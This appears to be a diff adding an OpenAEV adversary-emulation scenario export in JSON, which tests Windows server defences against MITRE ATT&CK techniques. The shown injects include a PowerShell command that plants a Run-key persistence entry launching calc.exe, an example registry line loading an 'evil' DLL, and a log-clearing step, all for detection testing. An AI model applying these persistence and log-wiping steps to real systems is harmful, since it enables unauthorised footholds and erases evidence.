@@ -1,0 +1,2360 @@
+{
+  "export_version" : 1,
+  "scenario_information" : {
+    "scenario_id" : "e8ddfc6b-b363-4f78-afbd-36a031bf3005",
+    "scenario_name" : "Simulating Intrusion and Maintaining Access on Windows Servers",
+    "scenario_description" : "The scenario simulates a sequence of intrusion and persistence activities on a Windows server, aligned with the MITRE ATT&CK framework—ranging from password guessing, privilege escalation, and code execution via PowerShell to establishing malicious persistence and clearing system traces. The primary objective is to comprehensively test the system's defensive capabilities, including Sysmon and Windows Event Log recording, Wazuh SIEM monitoring and alert detection, and the effectiveness of existing access control and server protection policies.",
+    "scenario_subtitle" : "",
+    "scenario_category" : "attack-scenario",
+    "scenario_main_focus" : "endpoint-protection",
+    "scenario_severity" : "high",
+    "scenario_message_header" : "SIMULATION HEADER",
+    "scenario_message_footer" : "SIMULATION FOOTER",
+    "scenario_mail_from" : "no-reply@openaev.io",
+    "scenario_tags" : [ "47df5168-71a2-4a5a-b51e-58174c634626", "3f688b6c-d922-4dc5-b2e1-659fbceb4087", "99dc8f62-a270-4948-8a74-93d30afe35ca", "f5317249-c6d3-475c-8705-a85b82e5d05c", "92742bbd-2566-420b-815d-c387e56b1eea", "f61acdd9-71f5-47b3-a3a0-081e4d9bcc93" ],
+    "scenario_documents" : [ ],
+    "scenario_dependencies" : null
+  },
+  "scenario_teams" : [ ],
+  "scenario_objectives" : null,
+  "scenario_users" : [ ],
+  "scenario_organizations" : [ ],
+  "scenario_injects" : [ {
+    "inject_id" : "946f15da-a252-4484-8f8d-f86452555342",
+    "inject_title" : "HKLM - Policy Settings Explorer Run Key",
+    "inject_description" : "",
+    "inject_country" : null,
+    "inject_city" : null,
+    "inject_enabled" : true,
+    "inject_content" : {
+      "expectations" : [ {
+        "multiSelectable" : false,
+        "expectation_type" : "PREVENTION",
+        "expectation_name" : "Prevention",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      }, {
+        "multiSelectable" : false,
+        "expectation_type" : "DETECTION",
+        "expectation_name" : "Detection",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      } ],
+      "obfuscator" : "plain-text",
+      "target_key_value_name" : "atomictest",
+      "payload" : "C:\\Windows\\System32\\calc.exe"
+    },
+    "inject_all_teams" : false,
+    "inject_depends_on" : [ ],
+    "inject_depends_duration" : 180,
+    "inject_injector_contract" : {
+      "convertedContent" : {
+        "config" : {
+          "type" : "openaev_implant",
+          "label" : {
+            "en" : "OpenAEV Implant",
+            "fr" : "OpenAEV Implant"
+          },
+          "color_dark" : "#000000",
+          "color_light" : "#000000"
+        },
+        "label" : {
+          "en" : "HKLM - Policy Settings Explorer Run Key",
+          "fr" : "HKLM - Policy Settings Explorer Run Key"
+        },
+        "manual" : false,
+        "fields" : [ {
+          "key" : "assets",
+          "label" : "Source assets",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset"
+        }, {
+          "key" : "asset_groups",
+          "label" : "Source asset groups",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset-group"
+        }, {
+          "key" : "obfuscator",
+          "label" : "Obfuscators",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "1",
+          "defaultValue" : [ "plain-text" ],
+          "choices" : [ {
+            "label" : "plain-text",
+            "value" : "plain-text"
+          }, {
+            "label" : "base64",
+            "value" : "base64"
+          } ],
+          "type" : "choice"
+        }, {
+          "key" : "expectations",
+          "label" : "Expectations",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "predefinedExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "availableExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "VULNERABILITY",
+            "expectation_name" : "Vulnerability",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "type" : "expectation"
+        }, {
+          "key" : "target_key_value_name",
+          "label" : "target_key_value_name",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "atomictest",
+          "type" : "text"
+        }, {
+          "key" : "payload",
+          "label" : "payload",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "C:\\Windows\\System32\\calc.exe",
+          "type" : "text"
+        } ],
+        "variables" : [ {
+          "key" : "user",
+          "label" : "User that will receive the injection",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "user.id",
+            "label" : "Id of the user in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.email",
+            "label" : "Email of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.firstname",
+            "label" : "First name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lastname",
+            "label" : "Last name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lang",
+            "label" : "Language of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "exercise",
+          "label" : "Exercise of the current injection",
+          "type" : "Object",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "exercise.id",
+            "label" : "Id of the exercise in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.name",
+            "label" : "Name of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.description",
+            "label" : "Description of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "teams",
+          "label" : "List of team names for the injection",
+          "type" : "String",
+          "cardinality" : "n",
+          "children" : [ ]
+        }, {
+          "key" : "player_uri",
+          "label" : "Player interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "challenges_uri",
+          "label" : "Challenges interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "scoreboard_uri",
+          "label" : "Scoreboard interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "lessons_uri",
+          "label" : "Lessons learned interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        } ],
+        "context" : { },
+        "atomicTesting" : true,
+        "contract_id" : "610fd822-ecae-4fc4-9a74-b6ab6d49b5cb",
+        "contract_attack_patterns_external_ids" : [ ],
+        "is_atomic_testing" : true,
+        "needs_executor" : true,
+        "platforms" : [ "Windows" ],
+        "domains" : [ {
+          "listened" : true,
+          "domain_id" : "994a38b8-0a97-425c-81c4-ed0923494161",
+          "domain_name" : "Endpoint",
+          "domain_color" : "#389CFF",
+          "domain_created_at" : "2026-07-13T17:17:13.795716Z",
+          "domain_updated_at" : "2026-07-13T17:17:13.795716Z"
+        } ]
+      },
+      "listened" : true,
+      "injector_contract_external_id" : null,
+      "injector_contract_labels" : {
+        "en" : "HKLM - Policy Settings Explorer Run Key",
+        "fr" : "HKLM - Policy Settings Explorer Run Key"
+      },
+      "injector_contract_manual" : false,
+      "injector_contract_content" : "{\"config\":{\"type\":\"openaev_implant\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"color_dark\":\"#000000\",\"color_light\":\"#000000\"},\"label\":{\"en\":\"HKLM - Policy Settings Explorer Run Key\",\"fr\":\"HKLM - Policy Settings Explorer Run Key\"},\"manual\":false,\"fields\":[{\"key\":\"assets\",\"label\":\"Source assets\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset\"},{\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset-group\"},{\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"1\",\"defaultValue\":[\"plain-text\"],\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"type\":\"choice\"},{\"key\":\"expectations\",\"label\":\"Expectations\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"predefinedExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"availableExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"VULNERABILITY\",\"expectation_name\":\"Vulnerability\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"type\":\"expectation\"},{\"key\":\"target_key_value_name\",\"label\":\"target_key_value_name\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"atomictest\",\"type\":\"text\"},{\"key\":\"payload\",\"label\":\"payload\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"C:\\\\Windows\\\\System32\\\\calc.exe\",\"type\":\"text\"}],\"variables\":[{\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[{\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\",\"cardinality\":\"1\",\"children\":[{\"key\":\"exercise.id\",\"label\":\"Id of the exercise in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.name\",\"label\":\"Name of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.description\",\"label\":\"Description of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\",\"cardinality\":\"n\",\"children\":[]},{\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}],\"context\":{},\"atomicTesting\":true,\"contract_id\":\"610fd822-ecae-4fc4-9a74-b6ab6d49b5cb\",\"contract_attack_patterns_external_ids\":[],\"is_atomic_testing\":true,\"needs_executor\":true,\"platforms\":[\"Windows\"],\"domains\":[{\"listened\":true,\"domain_id\":\"994a38b8-0a97-425c-81c4-ed0923494161\",\"domain_name\":\"Endpoint\",\"domain_color\":\"#389CFF\",\"domain_created_at\":\"2026-07-13T17:17:13.795716Z\",\"domain_updated_at\":\"2026-07-13T17:17:13.795716Z\"}]}",
+      "injector_contract_custom" : false,
+      "injector_contract_needs_executor" : true,
+      "injector_contract_platforms" : [ "Windows" ],
+      "injector_contract_tags" : [ "a2ab5716-fcd1-451a-bc6d-6e60f7156172", "321a5ff9-aaf1-4a69-9c74-ee62a279d346", "3f688b6c-d922-4dc5-b2e1-659fbceb4087", "fd41eeac-4eb0-45ae-b8d1-f3a9c654863d" ],
+      "injector_contract_payload" : {
+        "listened" : true,
+        "payload_id" : "3f2b79b9-9595-4c9e-85b8-e4710844d5a8",
+        "payload_type" : "Command",
+        "payload_name" : "HKLM - Policy Settings Explorer Run Key",
+        "payload_description" : "This test will create a HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run key value to launch calc.exe on boot. \n*Requires reboot\n",
+        "payload_platforms" : [ "Windows" ],
+        "payload_cleanup_executor" : "psh",
+        "payload_cleanup_command" : "Remove-ItemProperty -Path  \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\" -Name \"#{target_key_value_name}\"",
+        "payload_elevation_required" : true,
+        "payload_arguments" : [ {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "target_key_value_name",
+          "default_value" : "atomictest",
+          "description" : null,
+          "separator" : null
+        }, {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "payload",
+          "default_value" : "C:\\Windows\\System32\\calc.exe",
+          "description" : null,
+          "separator" : null
+        } ],
+        "payload_prerequisites" : [ ],
+        "payload_external_id" : "b5c9a9bc-dda3-4ea0-b16a-add8e81ab75f",
+        "payload_source" : "COMMUNITY",
+        "payload_expectations" : [ "PREVENTION", "DETECTION" ],
+        "payload_status" : "UNVERIFIED",
+        "payload_execution_arch" : "ALL_ARCHITECTURES",
+        "payload_collector_type" : "openaev_atomic_red_team",
+        "payload_detection_remediations" : [ ],
+        "payload_output_parsers" : [ ],
+        "payload_created_at" : "2026-07-14T03:13:24.388906Z",
+        "payload_updated_at" : "2026-07-14T03:13:24.388911Z",
+        "command_executor" : "psh",
+        "command_content" : "if (!(Test-Path -Path \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\")){\n  New-Item -ItemType Key -Path  \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\"\n}\nSet-ItemProperty -Path  \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\" -Name \"#{target_key_value_name}\" -Value \"#{payload}\"\n"
+      },
+      "injector_contract_created_at" : "2026-07-14T03:13:24.389770Z",
+      "injector_contract_updated_at" : "2026-07-15T07:53:15.012412Z",
+      "injector_contract_attack_patterns" : [ {
+        "attack_pattern_id" : "fba05cb9-9b5b-46b6-b398-5f04e8e8cf8e",
+        "attack_pattern_name" : "Registry Run Keys / Startup Folder",
+        "attack_pattern_description" : "Adversaries may achieve persistence by adding a program to a startup folder or referencing it with a Registry run key. Adding an entry to the \"run keys\" in the Registry or startup folder will cause the program referenced to be executed when a user logs in.(Citation: Microsoft Run Key) These programs will be executed under the context of the user and will have the account's associated permissions level.\n\nThe following run keys are created by default on Windows systems:\n\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce</code>\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Run</code>\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce</code>\n\nRun keys may exist under multiple hives.(Citation: Microsoft Wow6432Node 2018)(Citation: Malwarebytes Wow6432Node 2016) The <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnceEx</code> is also available but is not created by default on Windows Vista and newer. Registry run key entries can reference programs directly or list them as a dependency.(Citation: Microsoft Run Key) For example, it is possible to load a DLL at logon using a \"Depend\" key with RunOnceEx: <code>reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnceEx\\0001\\Depend /v 1 /d \"C:\\temp\\evil[.]dll\"</code> (Citation: Oddvar Moe RunOnceEx Mar 2018)\n\nPlacing a program within a startup folder will also cause that program to execute when a user logs in. There is a startup folder location for individual user accounts as well as a system-wide startup folder that will be checked regardless of which user account logs in. The startup folder path for the current user is <code>C:\\Users\\\\[Username]\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup</code>. The startup folder path for all users is <code>C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp</code>.\n\nThe following Registry keys can be used to set startup folder items for persistence:\n\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\User Shell Folders</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Shell Folders</code>\n* <code>HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Shell Folders</code>\n* <code>HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\User Shell Folders</code>\n\nThe following Registry keys can control automatic startup of services during boot:\n\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServicesOnce</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServicesOnce</code>\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServices</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\RunServices</code>\n\nUsing policy settings to specify startup programs creates corresponding values in either of two Registry keys:\n\n* <code>HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run</code>\n* <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run</code>\n\nPrograms listed in the load value of the registry key <code>HKEY_CURRENT_USER\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows</code> run automatically for the currently logged-on user.\n\nBy default, the multistring <code>BootExecute</code> value of the registry key <code>HKEY_LOCAL_MACHINE\\System\\CurrentControlSet\\Control\\Session Manager</code> is set to <code>autocheck autochk *</code>. This value causes Windows, at startup, to check the file-system integrity of the hard disks if the system has been shut down abnormally. Adversaries can add other programs or processes to this registry value which will automatically launch at boot.\n\nAdversaries can use these configuration locations to execute malware, such as remote access tools, to maintain persistence through system reboots. Adversaries may also use [Masquerading](https://attack.mitre.org/techniques/T1036) to make the Registry entries look as if they are associated with legitimate programs.",
+        "attack_pattern_external_id" : "T1547.001",
+        "attack_pattern_kill_chain_phases" : [ {
+          "phase_id" : "c4b5e611-54c6-4473-8b8e-ecb9427bc62a",
+          "phase_external_id" : "TA0004",
+          "phase_stix_id" : "x-mitre-tactic--5e29b093-294e-49e9-a803-dab3d73b77dd",
+          "phase_name" : "Privilege Escalation",
+          "phase_shortname" : "privilege-escalation",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to gain higher-level permissions.\n\nPrivilege Escalation consists of techniques that adversaries use to gain higher-level permissions on a system or network. Adversaries can often enter and explore a network with unprivileged access but require elevated permissions to follow through on their objectives. Common approaches are to take advantage of system weaknesses, misconfigurations, and vulnerabilities. Examples of elevated access include: \n\n* SYSTEM/root level\n* local administrator\n* user account with admin-like access \n* user accounts with access to specific system or perform specific function\n\nThese techniques often overlap with Persistence techniques, as OS features that let an adversary persist can execute in an elevated context.  ",
+          "phase_order" : 5
+        }, {
+          "phase_id" : "c8bbeb18-fd36-464e-8538-a3c4d1a0add5",
+          "phase_external_id" : "TA0003",
+          "phase_stix_id" : "x-mitre-tactic--5bc1d813-693e-4823-9961-abf9af4b0e92",
+          "phase_name" : "Persistence",
+          "phase_shortname" : "persistence",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to maintain their foothold.\n\nPersistence consists of techniques that adversaries use to keep access to systems across restarts, changed credentials, and other interruptions that could cut off their access. Techniques used for persistence include any access, action, or configuration changes that let them maintain their foothold on systems, such as replacing or hijacking legitimate code or adding startup code. ",
+          "phase_order" : 4
+        } ]
+      } ],
+      "injector_contract_domains" : [ "994a38b8-0a97-425c-81c4-ed0923494161" ],
+      "injector_contract_vulnerabilities" : [ ],
+      "injector_contract_atomic_testing" : true,
+      "injector_contract_import_available" : false,
+      "injector_contract_id" : "610fd822-ecae-4fc4-9a74-b6ab6d49b5cb",
+      "injector_contract_arch" : "ALL_ARCHITECTURES",
+      "injector_contract_injector_type" : "openaev_implant",
+      "injector_contract_payload_status" : "UNVERIFIED",
+      "injector_contract_injectors" : [ "49229430-b5b5-431f-ba5b-f36f599b0144" ],
+      "injector_contract_injector_names" : {
+        "49229430-b5b5-431f-ba5b-f36f599b0144" : "OpenAEV Implant"
+      }
+    },
+    "inject_tags" : [ ],
+    "inject_teams" : [ ],
+    "inject_documents" : [ ]
+  }, {
+    "inject_id" : "932e10bc-c261-4ebd-9fee-dad64a0c3bab",
+    "inject_title" : "Clear Logs",
+    "inject_description" : "",
+    "inject_country" : null,
+    "inject_city" : null,
+    "inject_enabled" : true,
+    "inject_content" : {
+      "expectations" : [ {
+        "multiSelectable" : false,
+        "expectation_type" : "PREVENTION",
+        "expectation_name" : "Prevention",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      }, {
+        "multiSelectable" : false,
+        "expectation_type" : "DETECTION",
+        "expectation_name" : "Detection",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      } ],
+      "obfuscator" : "plain-text",
+      "log_name" : "System"
+    },
+    "inject_all_teams" : false,
+    "inject_depends_on" : [ ],
+    "inject_depends_duration" : 300,
+    "inject_injector_contract" : {
+      "convertedContent" : {
+        "config" : {
+          "type" : "openaev_implant",
+          "label" : {
+            "en" : "OpenAEV Implant",
+            "fr" : "OpenAEV Implant"
+          },
+          "color_dark" : "#000000",
+          "color_light" : "#000000"
+        },
+        "label" : {
+          "en" : "Clear Logs",
+          "fr" : "Clear Logs"
+        },
+        "manual" : false,
+        "fields" : [ {
+          "key" : "assets",
+          "label" : "Source assets",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset"
+        }, {
+          "key" : "asset_groups",
+          "label" : "Source asset groups",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset-group"
+        }, {
+          "key" : "obfuscator",
+          "label" : "Obfuscators",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "1",
+          "defaultValue" : [ "plain-text" ],
+          "choices" : [ {
+            "label" : "plain-text",
+            "value" : "plain-text"
+          } ],
+          "type" : "choice"
+        }, {
+          "key" : "expectations",
+          "label" : "Expectations",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "predefinedExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "availableExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
